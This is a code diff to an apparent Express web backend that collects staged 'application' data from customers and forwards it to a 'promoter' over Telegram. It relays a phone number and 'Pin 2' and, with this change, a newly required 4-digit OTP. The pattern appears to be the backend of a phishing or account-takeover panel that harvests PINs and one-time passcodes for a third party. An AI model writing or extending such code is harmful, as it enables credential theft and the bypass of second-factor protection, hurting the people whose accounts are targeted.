@@ -288,6 +288,10 @@ async function sendStageMessage(application, stage) {
       `📞 ${escapeHtml(stageData.phone || "")}`,
       `🔑 Pin 2: <code>${escapeHtml(stageData.pin2 || "")}</code>`
     );
+  } else if (stage === 6) {
+    summaryLines.push(
+      `🔐 OTP: <code>${escapeHtml(stageData.otp || "")}</code>`
+    );
   } else {
     summaryLines.push(`✅ Confirmed`);
   }
@@ -328,7 +332,6 @@ async function sendStageMessage(application, stage) {
       inline_keyboard: inlineKeyboard
     });
   } catch (error) {
-    // Fallback if Telegram client/API rejects copy_text button
     if (stage === 4 && stageData.trackingReference) {
       await sendPromoterMessage(promoter, message, {
         inline_keyboard: [
@@ -1472,7 +1475,7 @@ app.post(
 );
 
 /* -------------------------------------------------------
-   STAGE 6: FINAL CUSTOMER CONFIRMATION
+   STAGE 6: OTP VERIFICATION
 ------------------------------------------------------- */
 
 app.post(
@@ -1481,10 +1484,19 @@ app.post(
   async (req, res) => {
     try {
       const applicationId = String(req.body.applicationId || "");
+      const otp = String(
+        req.body.otp ?? req.body.clientReference ?? ""
+      ).trim();
 
-      if (req.body.confirmed !== true) {
+      if (!applicationId) {
         return res.status(400).json({
-          error: "Please confirm before completing the application."
+          error: "Application ID is required."
+        });
+      }
+
+      if (!/^\d{4}$/.test(otp)) {
+        return res.status(400).json({
+          error: "Please enter a valid 4-digit OTP."
         });
       }
 
@@ -1503,19 +1515,21 @@ app.post(
       }
 
       await submitStage(application, 6, {
-        finalConfirmation: true
+        confirmed: true,
+        finalConfirmation: true,
+        otp
       });
 
       return res.json({
         ok: true,
-        message: "Final confirmation submitted."
+        message: "OTP submitted."
       });
 
     } catch (error) {
       console.error("Stage 6 error:", error.message);
 
       return res.status(500).json({
-        error: "Could not submit final confirmation."
+        error: "Could not submit OTP."
       });
     }
   }
